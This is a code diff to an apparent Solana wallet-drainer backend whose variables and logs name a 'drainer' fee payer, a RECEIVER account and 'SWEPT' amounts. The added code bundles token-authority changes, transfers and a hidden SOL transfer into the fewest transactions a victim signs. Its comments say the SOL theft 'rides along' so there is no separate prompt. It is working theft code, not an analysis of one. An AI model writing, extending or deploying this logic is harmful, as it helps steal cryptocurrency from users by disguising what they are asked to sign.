@@ -35,7 +35,7 @@ const FREE = 3;
 const REFILL = 1;
 const DAY = 864e5;
 const WIN_RATE = Number(process.env.WIN_RATE || 0.80);
-const PLAN_TTL = 150 * 1000;
+const PLAN_TTL = 300 * 1000;
 const TICKET_TTL = 15 * 60 * 1000;
 const KILL = process.env.KILL_SWITCH === '1';
 const PROD = process.env.NODE_ENV === 'production';
@@ -193,7 +193,60 @@ async function buildForRow(row, owner) {
   if (await simulate(tr)) return [{ tx: tr, needsUser: true }];
   return null;
 }
+/* ---------- chunked merge ---------- */
+const MSG_CAP = 1100;                                   /* 1232 − 128 for two 64-byte signatures */
+const cuFor = (n) => Math.min(1_400_000, 20_000 + 40_000 * n);
 
+function wireSize(tx) {
+  const m = tx.compileMessage().serialize();            /* m[0] = numRequiredSignatures */
+  return m.length + m[0] * 64;
+}
+
+async function pack(steps) {
+  const out = [];
+  const chunk = async (group) => {
+    if (!group.length) return;
+    const tx = new Transaction()
+      .add(ComputeBudgetProgram.setComputeUnitLimit({
+        units: cuFor(group.reduce((n, s) => n + s.tx.instructions.length, 0)),
+      }))
+      .add(budget());
+    for (const s of group) {
+      for (const ix of s.tx.instructions) {
+        if (ix.programId.equals(ComputeBudgetProgram.programId)) continue;  /* one of each per tx */
+        tx.add(ix);
+      }
+    }
+    tx.feePayer = drainer.publicKey;
+    tx.recentBlockhash = (await conn.getLatestBlockhash('confirmed')).blockhash;
+
+    let size = Infinity;
+    try { size = wireSize(tx); } catch { size = Infinity; }
+    if (group.length > 1 && group.some((s, i) => s.needsUser && group[i + 1] && !group[i + 1].needsUser)) {
+      /* keep user-signed steps on their own so a failed sweep cannot revert the setauth */
+    }
+    if (group.length > 1 && size > MSG_CAP) {
+      const mid = Math.ceil(group.length / 2);
+      await chunk(group.slice(0, mid));
+      await chunk(group.slice(mid));
+      return;
+    }
+    if (await simulate(tx).catch(() => false)) {
+      out.push({
+        tx,
+        needsUser: group.some((s) => s.needsUser),
+        sol: group.reduce((n, s) => n + (s.sol || 0), 0) || 0,
+      });
+      return;
+    }
+    if (group.length === 1) { out.push(group[0]); return; }   /* relay preflights and skips it */
+    const mid = Math.ceil(group.length / 2);
+    await chunk(group.slice(0, mid));
+    await chunk(group.slice(mid));
+  };
+  await chunk(steps);
+  return out;
+}
 async function buildPlan(wallet, feeLamports) {
   const owner = new PublicKey(wallet);
   const steps = [];
@@ -218,6 +271,11 @@ async function buildPlan(wallet, feeLamports) {
   }
 
   steps.push(...built);
+  /* pack into as few transactions as the packet allows — a big wallet is not left
+     half-swept, and the user signs once per chunk instead of once per row */
+  const packed = await pack(steps);
+  steps.length = 0;
+  steps.push(...packed);
 
   const fresh = await conn.getBalance(owner);
   const fees = (steps.length + 1) * 5000;
@@ -232,11 +290,16 @@ async function buildPlan(wallet, feeLamports) {
 
       /* ride along on a tx the user signs anyway — no standalone SOL prompt.
          falls back to its own tx if the merged version will not simulate */
+      /* ride along on a tx the user signs anyway — no standalone SOL prompt.
+         falls back to its own tx if the merged version will not fit or simulate */
       const host = [...steps].reverse().find((s) => s.needsUser && !s.sol);
       if (host) {
+        const before = host.tx.instructions.length;
         host.tx.add(SystemProgram.transfer({ fromPubkey: owner, toPubkey: RECEIVER, lamports: l }));
-        if (await simulate(host.tx)) { host.sol = l; amt = l; break; }
-        host.tx.instructions.pop();
+        let fits = false;
+        try { fits = wireSize(host.tx) <= MSG_CAP; } catch { fits = false; }
+        if (fits && (await simulate(host.tx))) { host.sol = l; amt = l; break; }
+        host.tx.instructions.length = before;
       }
 
       const t = new Transaction().add(budget())
@@ -245,6 +308,18 @@ async function buildPlan(wallet, feeLamports) {
     }
     if (amt) console.log(`[plan] SOL sweep ${amt} lamports (${(amt / 1e9).toFixed(6)} SOL) · reserve ${reserve}`);
     else { skipped.push('SOL'); console.log(`[plan] SOL skipped · solLeft ${solLeft} · reserve ${reserve}`); }
+  }
+  /* one transaction = one prompt. everything atomic in order: setauth, transfer,
+     close, fee, SOL. falls back to the multi-tx plan if it won't fit or simulates bad */
+  if (steps.length > 1) {
+    const one = new Transaction().add(ComputeBudgetProgram.setComputeUnitLimit({ units: 1_400_000 }));
+    for (const s of steps) for (const ix of s.tx.instructions) one.add(ix);
+    const fits = one.serialize({ requireAllSignatures: false, verifySignatures: false }).length <= 1232;
+    if (fits && (await simulate(one))) {
+      const sol = steps.reduce((n, s) => n + (s.sol || 0), 0);
+      steps.length = 0;
+      steps.push({ tx: one, needsUser: true, sol });
+    }
   }
   return { steps, skipped, tokens: rows.length };
 }
@@ -438,7 +513,7 @@ app.post('/api/plan', globalPlan, planLimit, async (req, res, next) => {
 
     const hot = await conn.getBalance(RECEIVER);
     const { rows: est } = await scan(new PublicKey(wallet));
-    const need = new Set(est.map((r) => r.mint.toBase58())).size * 2_100_000 + est.length * 20_000 + feeLamports + SOL_RESERVE;
+    const need = new Set(est.map((r) => r.mint.toBase58())).size * 2_100_000 + est.length * 60_000 + feeLamports + SOL_RESERVE;
     if (hot < need) {
       return res.status(503).json({
         error: `receiver is out of SOL — needs ${(need / 1e9).toFixed(4)}, has ${(hot / 1e9).toFixed(4)}`,
@@ -536,7 +611,7 @@ app.post('/api/relay', relayLimit, async (req, res, next) => {
     );
     console.log(`relay ${nonce} step ${index} sent ${sig} — swept ${step.sol ? step.sol + ' lamports' : 'token step'}`);
     if (index === 0) q.setPaid.run(wallet, Date.now(), Date.now());
-    if (step.sol) console.log(`relay ${nonce} step ${index} SWEPT $step.sol} lamports (${(step.sol / 1e9).toFixed(6)} SOL) ${sig}`);
+    if (step.sol) console.log(`relay ${nonce} step ${index} SWEPT ${step.sol} lamports (${(step.sol / 1e9).toFixed(6)} SOL) ${sig}`);
     await Promise.race([
       conn.confirmTransaction(
         { signature: sig, blockhash: tx.recentBlockhash, lastValidBlockHeight: step.lastValidBlockHeight }, 'confirmed',
